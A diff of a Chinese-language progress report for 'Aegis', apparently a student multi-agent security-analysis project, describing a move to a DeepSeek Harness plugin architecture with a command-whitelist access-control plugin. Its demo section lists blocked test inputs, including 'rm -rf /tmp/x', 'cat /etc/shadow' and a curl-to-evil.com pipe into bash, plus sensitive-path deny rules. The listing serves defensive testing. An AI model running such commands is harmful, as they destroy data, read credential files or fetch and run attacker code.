@@ -1,131 +1,98 @@
-# Aegis 阶段性进展、Demo 演示与后续工作建议
+# Aegis 阶段性进展、架构升级说明与 Demo 演示指南
 
-> **文件编号**：AEGIS-PROGRESS-001  
-> **更新日期**：2026 年 10 月 30 日  
-> **当前状态**：第一阶段闭环完成（TUI 终端看板 + Pi SDK 多角色协同 + 真实 DeepSeek API 接入）
+> **文件编号**：AEGIS-PROGRESS-002  
+> **更新日期**：2026 年 11 月 2 日  
+> **当前状态**：第二阶段架构升级完成（全面转向 **DeepSeek Harness 插件化架构 + 原生 Web/Desktop GUI + 命令白名单访问控制**）
 
-本文档面向导师、毕业设计评审专家及项目协作者，系统总结 Aegis 的阶段性研发成果、提供可立即上手体验的 4 种 Demo 运行入口，并结合开题报告（Proposal）明确提出下一步的工作建议与推进规划。
+本文档面向导师、毕业设计评审专家及项目协作者，系统总结 Aegis 的阶段性研发成果、**从 Pi SDK 全面转向 DeepSeek Harness 插件化架构的核心理由**、可立即上手体验的 Web GUI 与终端演示入口，以及下一步工作建议。
 
 ---
 
-## 一、当前阶段性研发进展总结
+## 一、核心架构演进：为什么从 Pi SDK 全面转向 DeepSeek Harness？
 
-截至 2026 年 10 月末，Aegis 严格按照开题报告设计目标，已完成**多角色异步协同核心、终端三区域看板、双阶段防幻觉门禁以及真实 DeepSeek API 后端**的完整闭环，并通过了真实调用测试：
+在开题答辩结束后，我们对第一阶段基于 Pi SDK 的代码进行了复盘，并将系统底座全面重构为 **DeepSeek Harness (`@deepseek-ai/dsh@0.2.0-rc.2`) 插件化架构**（三大独立插件位于 [`plugins/`](../plugins/) 目录）。做出这一更换的核心理由有以下三点：
 
-| 核心维度 | 规划目标 (Proposal) | 当前实际完成情况 | 对应代码与证据 |
+### 1. 告别手写外层调度死循环，代码逻辑大幅瘦身
+- **原先在 Pi SDK 中的痛点**：Pi SDK 更像一个基础开发包，本身不管多任务依赖流转。我们不得不手写近 700 行的外层控制器（`controller.mjs`），在循环里一个个创建独立的 `AgentSession`，手动把前一个角色的输出拼成提示词喂给下一个角色，再解析返回文本，外层胶水代码非常繁琐。
+- **切换到 DeepSeek Harness 后的优势**：DeepSeek Harness 原生内置了对话主循环与 `ctx.agentTeams` 多智能体团队服务（直接提供 `createTask` 任务图依赖管理与 `spawnTeammate` 并发队友派生）。重构后的门禁与编排插件（[`plugins/aegis-gates/index.mjs`](../plugins/aegis-gates/index.mjs)）直接复用原生团队服务，省去了整套手写外层循环，代码量直接缩减近一半，逻辑清晰度大幅提升。
+
+### 2. 真正的“零侵入、热插拔”权限收紧机制（`ctx.tools.guard`）
+- **原先在 Pi SDK 中的痛点**：每当想新加一条安全限制（比如“限制可执行命令与参数白名单”或“限制某个角色只能读不能写”），都必须去改动主控调度代码或重写工具包装函数。
+- **切换到 DeepSeek Harness 后的优势**：DeepSeek Harness 基于 Cordis 插件体系提供了全局工具拦截器 `ctx.tools.guard(...)`。我们新增的**命令与参数访问控制插件**（[`plugins/aegis-access-control/index.mjs`](../plugins/aegis-access-control/index.mjs)）完全独立于主程序——无需修改一行原有代码，只需在配置文件或图形界面插件管理器中挂载，即可在任何命令执行前强制校验白名单/黑名单、危险拼接符与敏感路径。更重要的是，多个插件的 `guard` 叠加时**天然遵循“单调收紧”原则**（只要任意一个安全插件拒绝，工具就绝不会执行）。
+
+### 3. 开箱即用的现代化 Web / Desktop 图形界面与原生插槽
+- **原先在 Pi SDK 中的痛点**：纯字符终端（TUI）在同时展示对话流、四阶段任务板、长篇 HTTP 取证原件以及实时修改白名单配置时，受限于终端行列数，操作和演示不够直观。
+- **切换到 DeepSeek Harness 后的优势**：DeepSeek Harness 自带完整的网页端（`dsh web`）与桌面端图形界面，并开放了后端路由接口（`ctx.server.route`）与前端界面插槽（`ctx.slots.inject`）。我们通过 [`plugins/aegis-console`](../plugins/aegis-console/index.mjs) 插件直接将 **「Aegis 监控台」** 嵌入原生网页端右上角，支持可视化查看证据链、门禁拦截记录，并能直接在网页上勾选命令白名单、实时测试越权命令拦截。
+
+---
+
+## 二、当前阶段性研发成果总览
+
+| 核心模块 | 插件/模块名称 | 当前实际完成情况 | 对应代码与实测产物 |
 | :--- | :--- | :--- | :--- |
-| **1. 交互与展示 (TUI)** | 统一控制台，支持执行步骤、任务板与证据黑板 (M-01, M-03) | **已全部实现**。基于 `@earendil-works/pi-tui` 构建三区域终端看板；小窗口自动转为全宽标签页，支持 `z` 一键放大焦点看板、`h` 切换 1 行极简/隐藏/详细标题栏。 | [src/ui/tui.mjs](../src/ui/tui.mjs)<br>[docs/cli-ui-design.md](../docs/cli-ui-design.md) |
-| **2. 真实模型后端** | 接入大模型驱动 Lead 规划与多角色协同 (M-02) | **已实测跑通**。接入官方 `deepseek/deepseek-flash`（关闭 thinking，耗时仅 9~31 秒，单次费用约 \$0.0018 美元）。系统完全内置本地运行，**无需宿主操作系统安装全局 `pi`**。 | [src/core/controller.mjs](../src/core/controller.mjs)<br>[result.json](../runs/20261029-233723-aegis/result.json) |
-| **3. 多角色异步分工** | 区分漏洞挖掘、渗透测试、应急分析与复核角色 (FR-01) | **已全部实现**。调度 `Lead`、`aegis-discovery`、`aegis-pentest`、`aegis-incident` 与 `aegis-verifier` 并发取证；任务图动态流转，前序任务准出后即时解锁下游任务。 | [config/pi/agents/](../config/pi/agents/)<br>[state.json](../runs/20261029-233723-aegis/state.json) |
-| **4. 准入与准出审查** | 程序门禁 + 独立复核，杜绝虚假完成与伪造引用 (FR-03, NFR-01~03) | **已全部实现**。**准入审查**检查授权与依赖；**准出验收**强制核对磁盘非空 `E#` 证据文件（**硬拦截虚假完成**），校验引用合法性（**硬拦截 `E-NONEXISTENT` 伪造引用**），结论经 Verifier 复测后晋升为 `F#`。 | [src/core/gates.mjs](../src/core/gates.mjs)<br>[blackboard.jsonl](../runs/20261029-233723-aegis/blackboard.jsonl) |
-| **5. 运行监控与介入** | 状态区分、停滞检测与暂停续接 (FR-06, M-05) | **已全部实现**。区分 `⏸ 等待依赖`、`▶ 工具运行中` 与 `⚠ 疑似停滞`；支持 `/steer` 人工下发引导、`/pause` 落盘检查点、`/resume` 磁盘证据核对（不重复跑已有证据）与 `/cancel` 输出阶段性报告。 | [src/core/monitor.mjs](../src/core/monitor.mjs)<br>[src/ui/commands.mjs](../src/ui/commands.mjs) |
-| **6. 评测与自动化产物** | 面向基准评测自动统计指标 (FR-08) | **已全部实现**。每次运行自动生成四分区 Markdown 安全报告（[report.md](../runs/20261029-233723-aegis/report.md)）和包含耗时、Token 用量、成本、工具调用与拦截次数的评测统计文件（[result.json](../runs/20261029-233723-aegis/result.json)）。 | [src/report/generator.mjs](../src/report/generator.mjs) |
+| **1. 命令与参数访问控制** | `@aegis/dsh-plugin-access-control` | **已全部实现并做成通用独立插件**。支持白名单/黑名单双模式、危险拼接符阻断（`;` / `|` / `$()` / `>`）、高危参数正则拦截（如 `git push --force`）、敏感路径保护（`/etc/shadow` / `.ssh`）及可选域名范围限制；支持在任何原生 DeepSeek Harness 中通过图形界面或 `--patch` 直接安装。 | [plugins/aegis-access-control/index.mjs](../plugins/aegis-access-control/index.mjs)<br>[plugins/aegis-access-control/package.json](../plugins/aegis-access-control/package.json) |
+| **2. 双阶段门禁与证据链** | `@aegis/dsh-plugin-gates` | **已全部实现**。注册 `aegis_gate_propose`、`aegis_collect_evidence`、`aegis_gate_verify`、`aegis_run_pipeline` 等工具；准入门禁检查授权与依赖，准出验收强制核对磁盘非空 `E#` 证据文件与 `SHA-256` 哈希（硬拦截虚假完成与伪造引用）。 | [plugins/aegis-gates/index.mjs](../plugins/aegis-gates/index.mjs)<br>[src/core/gates.mjs](../src/core/gates.mjs) |
+| **3. 原生 AgentTeams 多角色协同** | `@aegis/dsh-plugin-gates` | **已实测跑通**。复用 DeepSeek Harness 原生 `ctx.agentTeams.createTask` 与 `spawnTeammate`，按依赖顺序驱动 `T1 (discovery)` → `T2 (pentest)` / `T3 (incident)` → `T4 (verifier)`，接入真实 DeepSeek API，单次完整跑通 12 次 API 调用仅耗时约 25 秒、花费约 \$0.0023 美元。 | [runs/20261102-223128-aegis/result.json](../runs/20261102-223128-aegis/result.json)<br>[runs/20261102-223128-aegis/report.md](../runs/20261102-223128-aegis/report.md) |
+| **4. 网页端安全协同控制台** | `@aegis/dsh-plugin-console` | **已全部实现**。通过 `conversation.session.header.actions` 插槽在 DeepSeek Harness Web 界面注入「Aegis 监控台」按钮与抽屉，提供 **概览、证据链、门禁与停滞、访问控制** 四个实时标签页。 | [plugins/aegis-console/index.mjs](../plugins/aegis-console/index.mjs)<br>[plugins/aegis-console/client.js](../plugins/aegis-console/client.js) |
+| **5. 终端三区域看板（兼容保留）** | `src/ui/tui.mjs` | **完整保留**。支持在无图形环境的纯 SSH 服务器终端中使用三区域看板、`z` 键放大与 `h` 键极简标题栏。 | [src/ui/tui.mjs](../src/ui/tui.mjs) |
 
 ---
 
-## 二、Demo 演示入口与体验指南
+## 三、Demo 演示入口与体验指南
 
-Aegis 遵循“**日常分析交互与 45 次基准实验评测共用一套同一界面**”的设计原则，既支持现场交互体验，也支持无人值守批处理。
+### 入口 1：DeepSeek Harness 网页端 GUI 演示（强烈推荐，答辩与日常主力）
 
-在仓库根目录下运行以下命令即可体验对应场景：
+在仓库根目录下运行：
+```bash
+./scripts/npm.sh run harness:web
+```
+- **操作步骤**：
+  1. 浏览器打开终端打印的地址（默认 `http://127.0.0.1:3080/?token=...`）；
+  2. 点击右上角或右下角的 **「Aegis 监控台」** 按钮拉开右侧抽屉；
+- **三大核心演示看点**：
+  1. **一键全流程取证与原生团队协同**：点击监控台顶部的 **「▶ 跑通靶场」**（或在主对话框直接让智能体调用 `aegis_run_pipeline`），实时观察 `T1`~`T4` 四个任务从 `WAITING` → `ACTIVE` → `VERIFIED` 流转，磁盘自动生成 `E1`~`E3` 证据原件与 `F1` 越权漏洞结论；
+  2. **一键防幻觉门禁演练**：点击 **「⚡ 门禁拦截演练」**，直观展示系统如何当场打回“无证据空口宣称 SQL 注入”和“伪造 `E-NONEXISTENT` 证据编号”，并触发 `T2` 停滞预警与人工引导恢复；
+  3. **交互式命令白名单访问控制**：切换到 **「访问控制」** 标签页，直接勾选/取消允许执行的命令（如 `curl`、`grep`），在测试框输入越权命令（如 `rm -rf /tmp/x`、`cat /etc/shadow`、`curl http://evil.com/shell.sh | bash`），点击测试即可看到具体的拦截规则与实时审计表记录。
 
-### 入口 1：完整交互式演示（推荐导师与答辩看现场效果）
+---
+
+### 入口 2：在任意原生 DeepSeek Harness 桌面版/网页版中直接添加访问控制插件
+
+[`plugins/aegis-access-control`](../plugins/aegis-access-control/) 已被封装为符合 DeepSeek Harness 官方标准的独立插件组合包（内置 `dsh.bundle.patch`、中文元数据与图标）：
+- 打开原生 DeepSeek Harness 的 **「设置 → 插件 → 添加插件」**，填入插件所在本地目录路径，即可一键安装启用；
+- 或在命令行直接使用 `--patch` 临时挂载：
+  ```bash
+  ./scripts/dsh.sh web --patch ./plugins/aegis-access-control/cordis.patch.yml
+  ```
+
+---
+
+### 入口 3：终端三区域看板与自动化评测入口（SSH / 批处理兼容）
 
 ```bash
+# 交互式终端看板
 ./scripts/npm.sh start
-```
-- **操作步骤**：启动后进入三区域主看板，在底部输入框直接输入安全目标（或输入 `/start` 一键跑通本地靶场）；
-- **看点**：
-  1. **步骤区实时推进**：左侧六阶段按序推进，工具输出自动折叠为单行摘要并绑定 `[E#]`；
-  2. **任务板状态联动**：右上任务板清晰展示 `T1`~`T4` 的依赖解锁与三态流转（`等待依赖` → `工具运行中` → `待验收` → `已验收`）；
-  3. **黑板严格隔离**：右下黑板严格将已证实结论（`F#`）、客观观察（`O#`）与待验假设（`H#`）区分存放，严禁假设混入结论；
-  4. **原件穿透查看**：选准任意条目按 `Enter`，即时弹出取证原件窗口（展示磁盘路径、SHA-256 校验哈希与原始 HTTP 报文）。
 
----
-
-### 入口 2：核心技术亮点演示 —— 一键防幻觉与门禁演练
-
-进入界面后，在底部输入框输入：
-```text
-/fault
-```
-- **看点（直接展示系统的防御与监控能力）**：
-  1. **拦截虚假完成**：模拟 Worker 未执行工具即宣称“确认 SQL 注入”，准出验收自动打回并标记为拒绝；
-  2. **拦截伪造证据引用**：模拟模型引用不存在的 `E-NONEXISTENT` 编号，门禁核对磁盘无此文件，拒绝写入结论区；
-  3. **停滞预警与人工介入**：模拟 `T2` 任务超时无输出，状态自动转为 `⚠ 疑似停滞` 并弹出黄色预警栏。此时输入 `/steer T2 跳过慢速探测，仅验证订单2002`，系统立即按人工指令定向验证并恢复正常推进。
-
----
-
-### 入口 3：基准实验自动化入口（45 次批量评测与无人值守）
-
-```bash
+# 无人值守单次执行
 ./scripts/npm.sh start -- "Check http://10.10.20.15:8080 for web vulnerabilities and analyse ./logs/access.log"
 ```
-- 启动界面并直接带入初始任务，全自动执行取证、交叉复核、生成报告并落盘，全程无需触碰键盘，完全适用于论文实验的批处理统计。
-
----
-
-### 入口 4：历史运行成果查阅
-
-```bash
-./scripts/npm.sh start -- --resume runs/20261029-233723-aegis
-```
-- 直接加载真实 DeepSeek API 实测生成的运行快照，快速在终端中查阅已证实的未授权漏洞（`F1`）与日志攻击时间线（`O1`）。
-
----
-
-## 三、常用快捷键速查表
-
-| 操作方式 | 作用 |
-| :--- | :--- |
-| **`Tab`** 或 **`1` / `2` / `3`** | 在 **执行步骤区**、**任务板**、**证据黑板** 之间快速切换焦点（小窗口自动切换满屏标签页） |
-| **`z`**（或 `/z`） | **一键放大/还原焦点看板（Zoom Toggle）**：让当前看板撑满 100% 满宽，极大提升复杂证据与任务表的阅读体验 |
-| **`h`**（或 `/h`） | **顶部标题栏切换**：默认 **1 行极简条**（仅 70 列永不截断） ⇄ **完全隐藏**（0 行，最大化看板高度） ⇄ **详细 4 行盒** |
-| **`↑` / `↓` + `Enter`** | 选择条目并回车：展开步骤详情，或弹出原始证据文件（`E#`）的完整原件（含路径与哈希） |
-| **`/steer T# <指令>`** | 向指定任务下发人工引导并恢复执行 |
-| **`/pause` / `/resume`** | 暂停 / 从检查点恢复（自动核对已有证据，不重复执行） |
-| **`/cancel`** | 终止任务并根据当前黑板已有证据生成阶段性报告 |
-| **`/report`** | 查看最终四分区综合报告全文（按 `Esc` 或 `q` 返回三区域看板） |
-| **`/quit`** | 退出界面 |
 
 ---
 
 ## 四、下一步工作建议与推进规划
 
-结合毕业设计开题报告（Proposal）第二阶段要求与当前进展，对后续工作提出以下 4 点推进建议：
-
-### 1. 扩充真实渗透工具链与环境封装（针对 M-04 里程碑）
-- **现状**：目前已接入 HTTP 检查、日志分析、边界探测及独立复测等原型工具，验证了角色权限控制与证据落盘机制。
-- **建议**：
-  - 将真实安全工具（如 `nmap` 端口扫描、`sqlmap` 注入验证、`curl` 结构化请求封装或针对靶场的自定义 PoC 脚本）封装进 Worker 专用工具集；
-  - 严格保持当前架构的“只读/低破坏性/作用域限制”策略，所有新工具统一接入 `recordToolEvidence()` 自动落盘 `E#` 证据文件，确保模型无法伪造结果。
-
-### 2. 推进 45 次基准对比实验与量化数据收集
-- **现状**：端到端单次运行耗时仅 9~31 秒、单次调用花费仅 \$0.0018 美元，具备高并发与批量评测的高性价比优势。
-- **建议**：
-  - 按照 Proposal 规划的 3 类场景（Web 靶场、CTF 渗透、真实网络日志），分别在 NYU 单 Agent 基线与 Aegis 多 Agent 系统上执行各 15 次（共计 45 次）对照运行；
-  - 自动归集 `result.json` 中的关键指标：**任务成功率、总耗时、Token 用量与成本、虚假完成拦截次数、伪造引用拦截次数以及人工干预次数**，绘制论文所需的量化对比图表。
-
-### 3. 输出多模态报告与 Web 离线快照
-- **现状**：系统目前可在终端查看报告，并在运行结束时自动生成规范的四分区 `report.md`。
-- **建议**：
-  - 在生成 `report.md` 的同时，新增生成单文件自包含的 `report.html`；
-  - 内嵌攻击时间线拓扑图与漏洞复现 HTTP 报文对比，方便在学术汇报、答辩展示或直接向导师提交材料时无需开启终端即可在浏览器中翻阅。
-
-### 4. 落实协作者分工与协同规范
-- **现状**：协作者已提交《Aegis 项目变更与协作管理声明》，确立了版本控制与变更确认流程。
-- **建议**：
-  - 明确两人具体工作分工（例如：一人负责真实靶场搭建、基准实验批处理运行与指标统计；一人负责安全工具链扩展、报告多模态渲染与答辩材料准备）；
-  - 每次功能合并保持当前的线性 Rebase 流程，确保核心架构与实验代码演进清晰可追溯。
+1. **扩充安全专用工具白名单模板**：在 [`plugins/aegis-access-control`](../plugins/aegis-access-control/index.mjs) 中预设多套场景策略模板（如“Web 渗透只读探测模板”、“应急日志取证模板”、“通用开发安全沙箱模板”），支持在监控台一键切换；
+2. **推进 45 次基准对比实验**：利用当前稳定的 DeepSeek Harness 流水线（单次耗时约 25 秒、成本约 \$0.002 美元），批量运行 Web 靶场、CTF 与日志分析三类场景，导出 `result.json` 汇总成功率、成本与门禁拦截指标；
+3. **完善最终作品集与实验对比图表**：将双阶段门禁（`aegis-gates`）与命令级访问控制（`aegis-access-control`）的拦截数据整理进中期与最终报告。
 
 ---
 
 ## 五、相关核心文档直达
 
 - **简要用户使用手册**：[docs/user-guide.md](../docs/user-guide.md)
-- **CLI/TUI 终端界面设计文档**：[docs/cli-ui-design.md](../docs/cli-ui-design.md)
-- **最新实测报告样例**：[runs/20261029-233723-aegis/report.md](../runs/20261029-233723-aegis/report.md)
-- **最新实测指标数据**：[runs/20261029-233723-aegis/result.json](../runs/20261029-233723-aegis/result.json)
-- **开题报告（Proposal 英文版）**：[Aegis-Project-Proposal.md](Aegis-Project-Proposal.md)
-- **答辩 PPT 草稿与讲稿**：[演示/Aegis-Agent-PPT-草稿.md](演示/Aegis-Agent-PPT-草稿.md)
-- **团队协作与变更声明**：[Aegis-项目变更与协作管理声明.md](Aegis-项目变更与协作管理声明.md)
+- **团队 API 密钥与模型配置说明**：[Aegis-团队API密钥与模型配置说明.md](Aegis-团队API密钥与模型配置说明.md)
+- **文档写作与沟通风格规范**：[Aegis-文档写作与沟通风格规范.md](Aegis-文档写作与沟通风格规范.md)
+- **最新 DeepSeek Harness 实测报告**：[runs/20261102-223128-aegis/report.md](../runs/20261102-223128-aegis/report.md)
+- **最新 DeepSeek Harness 实测指标**：[runs/20261102-223128-aegis/result.json](../runs/20261102-223128-aegis/result.json)
+- **开题报告（Proposal 英文版，归档）**：[Aegis-Project-Proposal.md](Aegis-Project-Proposal.md)
+- **答辩 PPT 草稿与讲稿（归档）**：[演示/Aegis-Agent-PPT-草稿.md](演示/Aegis-Agent-PPT-草稿.md)
